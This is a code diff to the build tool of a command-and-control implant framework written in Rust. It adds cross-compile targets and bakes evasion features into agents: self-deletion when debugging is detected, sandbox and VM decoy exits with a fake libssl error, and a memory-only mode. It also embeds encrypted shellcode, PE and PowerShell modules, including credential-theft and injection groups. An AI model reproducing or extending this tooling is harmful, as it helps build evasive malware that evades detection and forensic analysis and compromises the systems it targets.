@@ -27,6 +27,15 @@ struct Cli {
     #[arg(long, default_value = "127.0.0.1")] host: String,
     #[arg(long, default_value = "4443")] port: String,
     #[arg(long, value_enum, default_value_t = Platform::Linux)] platform: Platform,
+    /// Cross-target override: replaces the --platform-derived Rust
+    /// target triple, e.g. armv7-unknown-linux-musleabihf or
+    /// aarch64-unknown-linux-musl. Requires `rustup target add <triple>`.
+    /// Format support: exe/service/stager only - dll/shellcode/donut
+    /// conversions are x64-Windows-specific. musl targets link
+    /// self-contained via rust-lld (no C toolchain needed); if C
+    /// dependencies creep in, point cargo at a cross linker via
+    /// CARGO_TARGET_<TRIPLE>_LINKER. See docs/builder.md.
+    #[arg(long)] target: Option<String>,
     #[arg(long, value_enum, default_value_t = Transport::Tls)] transport: Transport,
     #[arg(long, value_enum, default_value_t = ProfileArg::Default)] profile: ProfileArg,
     #[arg(long)] profile_file: Option<String>,
@@ -61,7 +70,9 @@ struct Cli {
     /// "spoofed-stack" (agent/mod.rs maps these onto SleepMaskKind; anything
     /// else falls back to ekko agent-side, so the builder rejects unknown
     /// values here).
-    #[arg(long, default_value = "ekko", value_parser = ["none", "ekko", "spoofed-stack"])]
+    /// Default "none": the ekko path silently exits the Windows agent at
+    /// the first passive teardown (fiber/heap-encryption defect) - opt in.
+    #[arg(long, default_value = "none", value_parser = ["none", "ekko", "spoofed-stack"])]
     sleep_mask: String,
     /// Use indirect syscall stubs instead of direct ntdll calls.
     #[arg(long, action = ArgAction::Set, default_value_t = true)]   indirect_syscalls: bool,
@@ -100,10 +111,10 @@ struct Cli {
     ///
     /// Use this to pre-wire multi-hop chains at build time:
     ///
-    ///   hop1: no --auto-pivot-port (operator starts listener manually)
-    ///   hop2: --auto-pivot-port 5002
-    ///   hop3: --auto-pivot-port 5003
-    ///   hop4: no --auto-pivot-port (leaf node, no downstream)
+    /// hop1: no --auto-pivot-port (operator starts listener manually)
+    /// hop2: --auto-pivot-port 5002
+    /// hop3: --auto-pivot-port 5003
+    /// hop4: no --auto-pivot-port (leaf node, no downstream)
     ///
     /// Omit (default) to disable - leaf nodes and direct-connect agents
     /// do not need this flag.
@@ -198,6 +209,31 @@ struct Cli {
     #[arg(long, default_value_t = false)]
     allow_vm: bool,
 
+    /// Bake the self-delete-on-detection opt-in into the built agent: when
+    /// the anti-debug battery trips, the agent deletes its own binary and
+    /// exits instead of falling back to the decoy exit. Sets
+    /// RCM_SELF_DELETE_ON_DETECTION=1 in the agent's compile environment
+    /// (selfdefense.rs reads it via option_env!; the runtime env var of the
+    /// same name still overrides the baked value). Default: off.
+    #[arg(long, default_value_t = false)]
+    self_delete_on_detection: bool,
+
+    /// Sandbox/VM trip policy baked into the agent: decoy (print the decoy
+    /// message, exit 1), quiet-exit (silent exit 0), self-remove (delete own
+    /// binary, exit 0), or ignore (keep running). A baked value WINS over
+    /// the agent's config file ([selfdefense] sandbox_policy) and the
+    /// RCM_SANDBOX_POLICY env var. Omit to leave the runtime layers in
+    /// control. --allow-vm wins over this flag (policy forced to ignore).
+    #[arg(long, value_parser = ["decoy", "quiet-exit", "self-remove", "ignore"])]
+    sandbox_policy: Option<String>,
+
+    /// Decoy message baked into the agent, printed to stderr when the
+    /// "decoy" policy fires. Any string; empty = silent exit 1. A baked
+    /// value WINS over the config file and RCM_DECOY_MESSAGE. Omit to keep
+    /// the built-in fake libssl loader error.
+    #[arg(long)]
+    decoy_message: Option<String>,
+
     // ── Artifact customization ──────────────────────────────────────────
     /// Artifact filename base override (sanitized to [A-Za-z0-9._-]).
     /// Replaces the default "<format>_<platform>_<id>" name in dist/;
@@ -251,6 +287,68 @@ struct Cli {
     /// after the build, success or failure.
     #[arg(long)]
     certs_dir: Option<String>,
+
+    // ── Modular dependency packaging ──────────────────────────────────
+    /// Full-capability agent: compile with all dep capability groups ON
+    /// (cargo feature `full` = dep-cred-native + dep-injection + dep-media
+    /// + dep-ps; see Cargo.toml). Without --full the builder ships the
+    /// SKELETON: --no-default-features --features core, and the gated
+    /// natives answer calls with a DEP_MISSING stub error.
+    #[arg(long, default_value_t = false)]
+    full: bool,
+
+    /// Console-subsystem agent (Windows): adds the cargo feature
+    /// "console-subsystem" to the agent compile, so the client keeps a
+    /// console window/stdout instead of running windowless. TEST BUILDS
+    /// ONLY (the Windows smoke test holds the agent as a foreground
+    /// child of a live ssh session). Never ship a --console agent.
+    #[arg(long, default_value_t = false)]
+    console: bool,
+
+    /// Deprecated no-op: skeleton is the DEFAULT profile now (kept so old
+    /// build scripts do not break). Use --full for the all-groups build.
+    #[arg(long, default_value_t = false, hide = true)]
+    skeleton: bool,
+
+    /// CI compile profile: trade agent-compile turnaround for link-time
+    /// optimization on the AGENT compile step only (client/stager/dll).
+    /// Overrides the [profile.release] LTO knobs for this invocation via
+    /// cargo --config (lto = "thin", codegen-units = 16) instead of the
+    /// default full-fat LTO / single codegen unit. opt-level "z",
+    /// panic = "abort", -Ztrim-paths, -Zbuild-std, the panic-immediate-abort
+    /// RUSTFLAGS and every remap/allow flag stay unchanged, so the binary
+    /// string surface is identical to a default build. Default: off (the
+    /// release opsec profile is unchanged). CI use only.
+    #[arg(long, default_value_t = false)]
+    ci_profile: bool,
+
+    /// Comma-separated extra cargo features to enable on the agent build
+    /// (Class A pre-packaged deps, e.g. "dep-media,dep-cred-native").
+    /// Shorthands map onto the dep groups: ps, cred-native, injection,
+    /// media (i.e. "--deps ps" == "--deps dep-ps").
+    /// Special token: "mem-only" is NOT a cargo feature - it compiles the
+    /// agent with --cfg dep_mem_only (the DiskCache store is compiled out
+    /// and the store factory is forced to MemoryOnly; see src/agent/deps.rs)
+    /// and stamps RCM_DEP_MODE=memory into the build config.
+    #[arg(long)]
+    deps: Option<String>,
+
+    /// Comma-separated id@version list of depot deps to embed into the
+    /// agent as an encrypted preload store. Blobs and manifests are read
+    /// from the depot dir and baked into a generated source file under
+    /// OUT_DIR at build time - nothing is committed to the repo.
+    #[arg(long)]
+    deps_preload: Option<String>,
+
+    /// Depot directory for --deps-preload. Default: $RCM_DEPOT_DIR.
+    #[arg(long)]
+    deps_preload_dir: Option<String>,
+
+    /// Dependency ABI version stamped into the agent build (x.y.z).
+    /// Default: 1.0.0. The agent reports it in its check-in; the server
+    /// rejects deps whose min_agent_abi exceeds it.
+    #[arg(long)]
+    dep_abi: Option<String>,
 }
 
 /// Parse a u32 given as decimal or 0x-prefixed hex (for --sc-hash).
@@ -297,10 +395,10 @@ enum Format {
 enum ScOutput { Bin, B64, C, Hex }
 
 /// Find the cargo binary. Checks (in order):
-///   1. $CARGO_HOME/bin/cargo - set in Docker image
-///   2. /usr/local/cargo/bin/cargo - rust:latest default install path
-///   3. ~/.cargo/bin/cargo - local user install
-///   4. `cargo` in $PATH - last resort
+/// 1. $CARGO_HOME/bin/cargo - set in Docker image
+/// 2. /usr/local/cargo/bin/cargo - rust:latest default install path
+/// 3. ~/.cargo/bin/cargo - local user install
+/// 4. `cargo` in $PATH - last resort
 fn find_cargo() -> PathBuf {
     // 1. $CARGO_HOME
     if let Ok(cargo_home) = std::env::var("CARGO_HOME") {
@@ -364,7 +462,7 @@ fn find_rustup() -> PathBuf {
 
 /// Resolve the toolchain channel from <project_root>/rust-toolchain.toml,
 /// the same file cargo/rustup honor. The pin may be a dated channel such
-/// as "nightly-2026-08-22"; probe, auto-install and the child pin below
+/// as "nightly-"; probe, auto-install and the child pin below
 /// must all use that exact name. Falls back to the floating "nightly"
 /// name when the file is missing or unparseable.
 fn resolve_toolchain_channel(project_root: &Path) -> String {
@@ -411,6 +509,27 @@ fn parse_valid_parents(raw: &str) -> Result<Vec<String>, String> {
 /// Validate the egress-proxy flags: credentials require a URL, and the URL
 /// needs an explicit scheme (the ProxyConfig.url form, e.g.
 /// http://proxy.corp.com:8080).
+/// Compose the builder-baked sandbox decoy override.
+///
+/// --allow-vm outranks --sandbox-policy/--decoy-message: an allow-vm build
+/// forces the agent policy to "ignore" (detection.rs::resolve_sandbox_decision),
+/// so baking decoy settings into it would be dead weight - they are dropped
+/// and the conflict is reported so the caller can warn.
+///
+/// Returns (effective policy, effective message, conflict-dropped?).
+fn compose_sandbox_policy(
+    allow_vm: bool,
+    policy: Option<String>,
+    message: Option<String>,
+) -> (Option<String>, Option<String>, bool) {
+    if allow_vm {
+        let conflict = policy.is_some() || message.is_some();
+        (None, None, conflict)
+    } else {
+        (policy, message, false)
+    }
+}
+
 fn check_proxy_flags(
     url: &Option<String>,
     user: &Option<String>,
@@ -439,6 +558,325 @@ fn check_proxy_flags(
     }
 }
 
+// ── Modular dependency packaging ───────────────────────────────────────
+//
+// Shared contract (agent side: F1, server side: F2):
+// - dep ABI version is an x.y.z triplet, default "1.0.0"
+// - dep kinds: rhai | pe | shellcode | ps1 | py | rules
+// - depot manifest.json carries exactly DEP_MANIFEST_FIELDS
+// - depot layout (tools/package_dep.sh):
+// <depot>/<id>-<version>.dep encrypted blob
+// <depot>/<id>-<version>.manifest.json contract manifest
+// The builder validates the depot entries, then hands build.rs a JSON
+// descriptor via RCM_DEP_PRELOAD; build.rs generates the embedded store
+// under OUT_DIR (see build.rs section 6). Nothing is committed.
+
+/// Default dep ABI stamped into agent builds. Passed to build.rs as
+/// RCM_DEP_ABI and surfaced to agent code via env!("RCM_DEP_ABI") in
+/// src/agent/deps.rs::DEP_ABI - that const is the single runtime source.
+const DEFAULT_DEP_ABI: &str = "1.0.0";
+
+/// Dep kinds accepted in depot manifests (shared contract).
+const DEP_KINDS: [&str; 6] = ["rhai", "pe", "shellcode", "ps1", "py", "rules"];
+
+/// Fields a depot manifest.json MUST carry (shared contract, exact names).
+const DEP_MANIFEST_FIELDS: [&str; 10] = [
+    "id", "version", "sha256", "size", "platforms",
+    "min_agent_abi", "min_server", "capabilities", "kind", "signature",
+];
+
+/// Everything the agent compile needs for the dep system: the feature
+/// selection, the ABI stamp, the storage-mode default and the preload
+/// descriptor consumed by build.rs.
+struct DepBuildConfig {
+    /// ABI version, passed as RCM_DEP_ABI (build.rs -> dep_stamp.rs).
+    abi: String,
+    /// Compile-time RCM_DEP_MODE default: "disk" or "memory".
+    mode: &'static str,
+    /// true when `--deps mem-only` was given: build.rs stamps
+    /// DEP_MEM_ONLY=true and RUSTFLAGS carries --cfg dep_mem_only.
+    mem_only: bool,
+    /// Extra cargo features from --deps (the mem-only token is removed).
+    features: Vec<String>,
+    /// JSON array of {"manifest": {...}, "blob_path": "..."} for build.rs.
+    preload_json: Option<String>,
+}
+
+/// Parse --deps CSV into (cargo features, mem_only). The token "mem-only"
+/// is special: it is NOT a cargo feature - it selects the compile-time
+/// cfg dep_mem_only plus the RCM_DEP_MODE=memory default. Bare capability
+/// shorthands (ps, cred-native, injection, media) map onto the dep-*
+/// feature names so the DEP_MISSING stub hint "--deps ps" works verbatim.
+/// Remaining feature tokens must match [A-Za-z0-9._-] and are passed to
+/// cargo verbatim; cargo fail-fast rejects unknown feature names.
+fn parse_deps_csv(raw: &str) -> Result<(Vec<String>, bool), String> {
+    let mut features: Vec<String> = Vec::new();
+    let mut mem_only = false;
+    for tok in raw.split(',') {
+        let tok = tok.trim();
+        if tok.is_empty() {
+            return Err("--deps: empty entry (remove stray commas)".into());
+        }
+        if tok == "mem-only" {
+            mem_only = true;
+            continue;
+        }
+        if tok.len() > 64
+            || !tok.chars().all(|c| c.is_ascii_alphanumeric() || c == '.' || c == '_' || c == '-')
+        {
+            return Err(format!(
+                "--deps: '{}' is not a valid cargo feature name ([A-Za-z0-9._-])",
+                tok
+            ));
+        }
+        let feature = match tok {
+            "ps"         => "dep-ps",
+            "cred-native" => "dep-cred-native",
+            "injection"  => "dep-injection",
+            "media"      => "dep-media",
+            other        => other,
+        };
+        if !features.iter().any(|f| f == feature) {
+            features.push(feature.to_string());
+        }
+    }
+    Ok((features, mem_only))
+}
+
+/// Parse --deps-preload "id@version,..." into (id, version) pairs. ids
+/// become depot path components, so [A-Za-z0-9._-] only; versions reject
+/// path separators and control characters.
+fn parse_preload_spec(raw: &str) -> Result<Vec<(String, String)>, String> {
+    let mut out: Vec<(String, String)> = Vec::new();
+    for entry in raw.split(',') {
+        let entry = entry.trim();
+        if entry.is_empty() {
+            return Err("--deps-preload: empty entry (remove stray commas)".into());
+        }
+        let (id, ver) = entry
+            .split_once('@')
+            .ok_or_else(|| format!("--deps-preload: '{}' must be id@version", entry))?;
+        if id.is_empty() || id.len() > 64
+            || !id.chars().all(|c| c.is_ascii_alphanumeric() || c == '.' || c == '_' || c == '-')
+        {
+            return Err(format!(
+                "--deps-preload: invalid id '{}' (expected [A-Za-z0-9._-])",
+                id
+            ));
+        }
+        if ver.is_empty() || ver.len() > 64
+            || ver.chars().any(|c| c.is_control() || c == '/' || c == '\\' || c == '@')
+        {
+            return Err(format!("--deps-preload: invalid version in '{}'", entry));
+        }
+        if out.iter().any(|(i, _)| i == id) {
+            return Err(format!("--deps-preload: duplicate id '{}'", id));
+        }
+        out.push((id.to_string(), ver.to_string()));
+    }
+    Ok(out)
+}
+
+/// Validate an x.y.z ABI version for --dep-abi (strict numeric triplet).
+fn validate_dep_abi(v: &str) -> Result<(), String> {
+    let parts: Vec<&str> = v.split('.').collect();
+    if parts.len() != 3
+        || parts.iter().any(|p| p.is_empty() || p.len() > 5
+            || !p.chars().all(|c| c.is_ascii_digit()))
+    {
+        return Err(format!("--dep-abi '{}' is not an x.y.z version", v));
+    }
+    Ok(())
+}
+
+/// Assemble the cargo feature list for an agent compile. The SKELETON is
+/// the default: builds start from bare "core" (default features OFF) and
+/// only --full selects the complete "full" meta-feature (all dep capability
+/// groups). --console adds the test-only "console-subsystem" feature,
+/// --deps extras follow, and non-debug builds always get agent-quiet
+/// (tracing callsite suppression). Order is stable and duplicates are
+/// removed.
+fn assemble_feature_list(full: bool, debug: bool, console: bool, extra: &[String]) -> Vec<String> {
+    let mut out: Vec<String> = Vec::new();
+    if full {
+        out.push("full".to_string());
+    } else {
+        out.push("core".to_string());
+    }
+    if console {
+        out.push("console-subsystem".to_string());
+    }
+    for f in extra {
+        if !out.iter().any(|x| x == f) {
+            out.push(f.clone());
+        }
+    }
+    if !debug && !out.iter().any(|x| x == "agent-quiet") {
+        out.push("agent-quiet".to_string());
+    }
+    out
+}
+
+/// Validate a depot manifest.json against the shared contract. Returns
+/// the manifest value unchanged on success; every violation is a hard
+/// error with the file path in the message.
+fn validate_dep_manifest(
+    v: &serde_json::Value,
+    want_id: &str,
+    want_version: &str,
+    file: &Path,
+) -> Result<serde_json::Value> {
+    let obj = v.as_object().ok_or_else(|| {
+        anyhow::anyhow!("depot manifest {} is not a JSON object", file.display())
+    })?;
+    for f in DEP_MANIFEST_FIELDS {
+        if !obj.contains_key(f) {
+            anyhow::bail!(
+                "depot manifest {} is missing required field '{}'",
+                file.display(), f
+            );
+        }
+    }
+    let get_str = |k: &str| obj[k].as_str().unwrap_or("");
+    if get_str("id") != want_id || get_str("version") != want_version {
+        anyhow::bail!(
+            "depot manifest {} is for {}@{}, not the requested {}@{}",
+            file.display(), get_str("id"), get_str("version"), want_id, want_version
+        );
+    }
+    let sha = get_str("sha256");
+    if sha.len() != 64 || !sha.chars().all(|c| c.is_ascii_hexdigit()) {
+        anyhow::bail!(
+            "depot manifest {} has an invalid sha256 (expect 64 hex chars)",
+            file.display()
+        );
+    }
+    if !obj["size"].is_u64() {
+        anyhow::bail!(
+            "depot manifest {} field 'size' must be an unsigned integer",
+            file.display()
+        );
+    }
+    for arr in ["platforms", "capabilities"] {
+        if !obj[arr].is_array() {
+            anyhow::bail!(
+                "depot manifest {} field '{}' must be an array",
+                file.display(), arr
+            );
+        }
+    }
+    let kind = get_str("kind");
+    if !DEP_KINDS.contains(&kind) {
+        anyhow::bail!(
+            "depot manifest {} has unknown kind '{}' (expected one of: {})",
+            file.display(), kind, DEP_KINDS.join(", ")
+        );
+    }
+    for k in ["min_agent_abi", "min_server"] {
+        if get_str(k).is_empty() {
+            anyhow::bail!(
+                "depot manifest {} field '{}' must be a non-empty version string",
+                file.display(), k
+            );
+        }
+    }
+    // signature is hex ed25519 (128 hex chars) over the canonical JSON of
+    // the other fields (canonical contract: src/agent/deps.rs). Agents
+    // refuse manifests without a valid signature, so unsigned depot entries
+    // are rejected here rather than embedded dead-on-arrival.
+    let sig = get_str("signature");
+    if sig.len() != 128 || !sig.chars().all(|c| c.is_ascii_hexdigit()) {
+        anyhow::bail!(
+            "depot manifest {} has an invalid signature (expect 128 hex chars)",
+            file.display()
+        );
+    }
+    Ok(v.clone())
+}
+
+/// Read the selected id@version blobs + manifests from the depot dir and
+/// build the RCM_DEP_PRELOAD descriptor JSON consumed by build.rs.
+fn build_preload_json(depot: &Path, specs: &[(String, String)]) -> Result<String> {
+    let mut entries = Vec::with_capacity(specs.len());
+    for (id, ver) in specs {
+        let base = format!("{}-{}", id, ver);
+        let blob_path = depot.join(format!("{}.dep", base));
+        let manifest_path = depot.join(format!("{}.manifest.json", base));
+        if !blob_path.is_file() {
+            anyhow::bail!(
+                "--deps-preload: blob not found: {} (package it with tools/package_dep.sh)",
+                blob_path.display()
+            );
+        }
+        let blob_len = fs::metadata(&blob_path)
+            .with_context(|| format!("cannot stat {}", blob_path.display()))?
+            .len();
+        if blob_len == 0 {
+            anyhow::bail!("--deps-preload: blob is empty: {}", blob_path.display());
+        }
+        let manifest_text = fs::read_to_string(&manifest_path).with_context(|| {
+            format!("--deps-preload: manifest not readable: {}", manifest_path.display())
+        })?;
+        let manifest: serde_json::Value = serde_json::from_str(&manifest_text).with_context(|| {
+            format!("--deps-preload: manifest is not valid JSON: {}", manifest_path.display())
+        })?;
+        let manifest = validate_dep_manifest(&manifest, id, ver, &manifest_path)?;
+        let abs_blob = blob_path.canonicalize().with_context(|| {
+            format!("cannot resolve blob path {}", blob_path.display())
+        })?;
+        entries.push(json!({ "manifest": manifest, "blob_path": abs_blob }));
+    }
+    Ok(serde_json::to_string(&entries)?)
+}
+
+/// Resolve the full dep build configuration from the CLI flags. Runs in
+/// the validation-gate phase of main() (before key material is minted) so
+/// a rejected dep spec never leaves orphan server keys behind.
+fn build_dep_config(cli: &Cli) -> Result<DepBuildConfig> {
+    let abi = cli.dep_abi.clone().unwrap_or_else(|| DEFAULT_DEP_ABI.to_string());
+    validate_dep_abi(&abi).map_err(anyhow::Error::msg)?;
+
+    let (features, mem_only) = match &cli.deps {
+        Some(csv) => parse_deps_csv(csv).map_err(anyhow::Error::msg)?,
+        None => (Vec::new(), false),
+    };
+
+    let preload_json = match &cli.deps_preload {
+        Some(spec) => {
+            let specs = parse_preload_spec(spec).map_err(anyhow::Error::msg)?;
+            let depot = match &cli.deps_preload_dir {
+                Some(d) => PathBuf::from(d),
+                None => std::env::var("RCM_DEPOT_DIR").map(PathBuf::from).map_err(|_| {
+                    anyhow::anyhow!(
+                        "--deps-preload needs a depot directory: pass --deps-preload-dir \
+                         or set RCM_DEPOT_DIR"
+                    )
+                })?,
+            };
+            if !depot.is_dir() {
+                anyhow::bail!("depot directory not found: {}", depot.display());
+            }
+            let json = build_preload_json(&depot, &specs)?;
+            println!(
+                "[*] Deps preload: {} entr{} from {}",
+                specs.len(),
+                if specs.len() == 1 { "y" } else { "ies" },
+                depot.display()
+            );
+            Some(json)
+        }
+        None => None,
+    };
+
+    Ok(DepBuildConfig {
+        abi,
+        mode: if mem_only { "memory" } else { "disk" },
+        mem_only,
+        features,
+        preload_json,
+    })
+}
+
 /// Extract the `channel = "..."` value from rust-toolchain.toml content.
 /// Minimal line parse: comment tails and blank lines are ignored, single
 /// or double quotes are accepted.
@@ -457,8 +895,8 @@ fn parse_toolchain_channel(content: &str) -> Option<String> {
 
 /// Locate the project root - the directory containing Cargo.toml.
 /// Checks (in order):
-///   1. Current working directory
-///   2. Directory containing this binary
+/// 1. Current working directory
+/// 2. Directory containing this binary
 fn find_project_root() -> Option<PathBuf> {
     // 1. CWD
     if let Ok(cwd) = std::env::current_dir() {
@@ -762,6 +1200,17 @@ fn main() -> Result<()> {
     // (agent/mod.rs), not a percentage - the cap is 60000 ms.
     if cli.jitter_min > 60000 { anyhow::bail!("--jitter-min cannot exceed 60000 ms."); }
 
+    // --allow-vm outranks the decoy overrides: environment checks must
+    // never stop an allow-vm build, so baked decoy settings are dropped.
+    let (sandbox_policy_baked, decoy_message_baked, decoy_conflict) = compose_sandbox_policy(
+        cli.allow_vm,
+        cli.sandbox_policy.clone(),
+        cli.decoy_message.clone(),
+    );
+    if decoy_conflict {
+        println!("[!] --allow-vm wins: --sandbox-policy/--decoy-message ignored (policy forced to ignore).");
+    }
+
     // ── Parse guard_hours into start/end ──────────────────────────────
     // The API passes this as "HH-HH" (e.g. "8-18"). Omitting it leaves
     // both values at 0, which the agent treats as "no time-window check".
@@ -905,6 +1354,31 @@ fn main() -> Result<()> {
     let valid_parents = parse_valid_parents(&cli.valid_parents).map_err(anyhow::Error::msg)?;
     check_proxy_flags(&cli.proxy_url, &cli.proxy_user, &cli.proxy_pass).map_err(anyhow::Error::msg)?;
 
+    // ── Dependency packaging: features / preload / ABI stamp ──────────
+    // Validated HERE, with the other gates, so a rejected dep spec leaves
+    // no orphan key material in dist/ or the build_keys DB.
+    let dep_cfg = build_dep_config(&cli)?;
+    if cli.skeleton {
+        println!("[!] --skeleton is deprecated: skeleton is the default profile now (use --full for all capability groups).");
+    }
+    if cli.full {
+        println!("[*] Full build:   all dep capability groups ON (feature \"full\")");
+    } else {
+        println!("[*] Skeleton:     --no-default-features --features core (default; gated natives answer DEP_MISSING)");
+    }
+    if cli.console {
+        println!("[!] Console:      console-subsystem ON - TEST BUILD ONLY (agent shows a console window/stdout; never ship)");
+    }
+    if dep_cfg.mem_only {
+        println!("[*] Dep mode:     memory-only (--cfg dep_mem_only: disk cache compiled out of the agent; RCM_DEP_MODE=memory stamped)");
+    }
+    if cli.ci_profile {
+        println!("[*] Profile: ci (fast compile, thin LTO, cgu=16)");
+    }
+    if cli.dep_abi.is_some() {
+        println!("[*] Dep ABI:      {} (operator override)", dep_cfg.abi);
+    }
+
     // ── format bin: parse the pipeline up front ───────────────────────
     // The first stage selects the source artifact (pe|exe|dll -> build the
     // matching Rust agent bin; pic -> compile the PIC C template with no
@@ -938,7 +1412,7 @@ fn main() -> Result<()> {
     // ── Save server artifacts ─────────────────────────────────────────
     save_server_artifacts(&project_root, &build_id, &signing_key, &final_profile)?;
 
-    if let Err(e) = try_update_local_db(&project_root, &build_id, &signing_key, &final_profile, &challenge_key_bytes) {
+    if let Err(e) = try_update_local_db(&project_root, &build_id, &signing_key, &final_profile, &challenge_key_bytes, &cli) {
         println!("[!] Could not auto-update local DB: {}", e);
         println!("[*] Import 'dist/server_keys_{}.json' manually.", build_id);
     }
@@ -958,7 +1432,7 @@ fn main() -> Result<()> {
 
     // Fallback profiles are parsed as the shared FallbackConfig type. The
     // file format is the field-name-free positional seq (see common.rs):
-    //   [[endpoint, ...], strategy_tag, dead_time_secs]
+    // [[endpoint, ...], strategy_tag, dead_time_secs]
     // with endpoint = [host, port, transport_tag, profile, proxy, priority,
     // weight, max_failures] (trailing elements optional).
     let fallback_cfg: rcm::common::FallbackConfig = if let Some(path) = &cli.fallback_file {
@@ -1046,6 +1520,19 @@ fn main() -> Result<()> {
         cli.guard_no_system,    // 31
         // ── Pivot auto-cascade (null when not set) ────────────────────
         cli.auto_pivot_port,    // 32
+        // 33-36 (country, enroll_mode, dead_drop, update_health_timeout)
+        // must be padded EXPLICITLY: serde defaults only apply to missing
+        // TRAILING elements, so omitting them would shift sandbox_policy /
+        // decoy_message four positions earlier and corrupt the config
+        // (null sandbox_policy landed in `country: String` and aborted
+        // every build with "invalid type: null, expected a string").
+        "",                     // 33: country (default)
+        "",                     // 34: enroll_mode (default)
+        serde_json::Value::Null,// 35: dead_drop (default)
+        60,                     // 36: update_health_timeout_secs (default)
+        // ── Sandbox decoy override (null = no builder override) ───────
+        sandbox_policy_baked,   // 37: sandbox_policy
+        decoy_message_baked,    // 38: decoy_message
     ]);
 
     let config: rcm::common::C2Config = serde_json::from_value(config_value)
@@ -1068,7 +1555,11 @@ fn main() -> Result<()> {
     }).to_string();
 
     // ── Compile ───────────────────────────────────────────────────────
-    let (target, ext) = match cli.platform {
+    // Windows agents cross-compile to x86_64-pc-windows-gnu. All windows
+    // FFI is cfg-gated, so a host `cargo check` never resolves it: run
+    // tools/check-windows-cross.sh (the exact compile the Docker agents
+    // stage runs) before pushing changes to windows-gated code.
+    let (platform_target, platform_ext) = match cli.platform {
         Platform::Linux     => ("x86_64-unknown-linux-gnu", ""),
         Platform::LinuxMusl => ("x86_64-unknown-linux-musl", ""),
         Platform::Windows => ("x86_64-pc-windows-gnu", ".exe"),
@@ -1080,6 +1571,33 @@ fn main() -> Result<()> {
         }
     };
 
+    // target overrides the platform-derived triple (cross-compiles,
+    // e.g. ARM/ARM64 musl). The --platform value still drives everything
+    // else (format validation, PE resources, config defaults).
+    let (target, ext): (String, &str) = match &cli.target {
+        Some(raw) => {
+            let t = raw.trim().to_string();
+            if let Err(e) = validate_cross_target(&t) {
+                anyhow::bail!("--target {}: {}", raw, e);
+            }
+            // dll/shellcode/donut conversions embed x64-Windows stubs and
+            // PE verification - refuse them for arbitrary triples instead
+            // of shipping a broken artifact.
+            if !matches!(cli.format, Format::Exe | Format::Service | Format::Stager) {
+                anyhow::bail!(
+                    "--target {} supports only --format exe/service/stager; \
+                     dll/shellcode/donut conversions are x64-Windows-specific",
+                    t
+                );
+            }
+            let e = if t.contains("windows") { ".exe" } else { "" };
+            println!("[*] Cross-target override: {} (from --platform {:?})", t, cli.platform);
+            (t, e)
+        }
+        None => (platform_target.to_string(), platform_ext),
+    };
+    let target = target.as_str();
+
     // Verify the target is installed before wasting time on compilation.
     //
     // The original code called `cargo target list --installed`, but
@@ -1090,7 +1608,7 @@ fn main() -> Result<()> {
     // The correct tool is `rustup target list --installed`. rustup lives
     // in $CARGO_HOME/bin/ alongside cargo, so find_rustup() mirrors the
     // same resolution logic as find_cargo().
-    if cli.platform == Platform::Windows {
+    if cli.platform == Platform::Windows || cli.target.is_some() {
         let rustup_bin = find_rustup();
         let target_check = Command::new(&rustup_bin)
             .args(["target", "list", "--installed"])
@@ -1101,11 +1619,25 @@ fn main() -> Result<()> {
             .unwrap_or(false);
 
         if !installed {
-            anyhow::bail!(
-                "Rust target '{}' is not installed.\n\
-                 Run: rustup target add {}",
-                target, target
-            );
+            // custom cross targets get one auto-install attempt before
+            // bailing (rustup target add <triple>); the pinned toolchain
+            // channel is resolved below, so the plain add targets the
+            // default toolchain and the build pins the channel later.
+            let added = cli.target.is_some() && Command::new(&rustup_bin)
+                .args(["target", "add", target])
+                .status()
+                .map(|s| s.success())
+                .unwrap_or(false);
+            if !added {
+                anyhow::bail!(
+                    "Rust target '{}' is not installed.\n\
+                     Run: rustup target add {}\n\
+                     musl ARM targets link self-contained via rust-lld; if a C \
+                     dependency needs a linker, set CARGO_TARGET_<TRIPLE>_LINKER \
+                     (docs/builder.md).",
+                    target, target
+                );
+            }
         }
     }
 
@@ -1144,7 +1676,19 @@ fn main() -> Result<()> {
         println!("[!] --allow-vm: VM/sandbox environment check disabled in this build.");
     } else {
         println!("[i] VM check armed: this agent decoy-exits on KVM/QEMU/VMware targets");
-        println!("    (prints a fake libssl.so.1.1 error, then exits). Use --allow-vm for lab/VM targets.");
+        println!("    (default policy: fake libssl.so.1.1 error, exit 1; --sandbox-policy/--decoy-message customize).");
+        println!("    Use --allow-vm for lab/VM targets.");
+    }
+    // Note: --self-delete-on-detection is baked in by agent_compile_command
+    // (RCM_SELF_DELETE_ON_DETECTION), mirroring --allow-vm.
+    if cli.self_delete_on_detection {
+        println!("[!] --self-delete-on-detection: agent deletes its binary and exits when the anti-debug battery trips.");
+    }
+    if let Some(p) = &sandbox_policy_baked {
+        println!("[*] Sandbox policy: {} (builder-baked; overrides agent env + config file)", p);
+    }
+    if let Some(m) = &decoy_message_baked {
+        println!("[*] Decoy message baked ({} chars; overrides agent env + config file)", m.chars().count());
     }
     // glibc floor warning: gnu-linked linux agents require the build image's
     // glibc at runtime (currently trixie, >= 2.38). Older targets need the
@@ -1174,7 +1718,7 @@ fn main() -> Result<()> {
     let cargo_home = std::env::var("CARGO_HOME").unwrap_or_else(|_| "/usr/local/cargo".to_string());
 
     // Toolchain channel: taken from the project's rust-toolchain.toml so a
-    // dated pin (e.g. "nightly-2026-08-22", which is the ONLY form installed
+    // dated pin (e.g. "nightly-", which is the ONLY form installed
     // in the dated Docker images) is probed/installed/pinned by its exact
     // name instead of the floating "nightly".
     let toolchain_channel = resolve_toolchain_channel(&project_root);
@@ -1259,12 +1803,12 @@ fn main() -> Result<()> {
         //
         // Without this, the *prebuilt* core/std still fingerprint the binary
         // as Rust:
-        //   - `/rustc/<commit>/library/{core,std,alloc}/...` panic-location
-        //     paths (location-detail only applies to crates compiled with it,
-        //     and the shipped std was compiled WITHOUT it),
-        //   - std panic message strings: "called `Option::unwrap()` on a
-        //     `None` value", "thread '<name>' panicked at", index/OOB texts,
-        //   - the `RUST_BACKTRACE` env-var name from std's backtrace support.
+        // - `/rustc/<commit>/library/{core,std,alloc}/...` panic-location
+        // paths (location-detail only applies to crates compiled with it,
+        // and the shipped std was compiled WITHOUT it),
+        // - std panic message strings: "called `Option::unwrap()` on a
+        // `None` value", "thread '<name>' panicked at", index/OOB texts,
+        // - the `RUST_BACKTRACE` env-var name from std's backtrace support.
         //
         // -Zbuild-std recompiles std for the agent target so
         // -Zlocation-detail=none and -Ztrim-paths cover it too;
@@ -1334,9 +1878,15 @@ fn main() -> Result<()> {
     // Missing windres / non-Windows target / non-exe format: warn + continue.
     let mut icon_build: Option<(PathBuf, PathBuf)> = None;
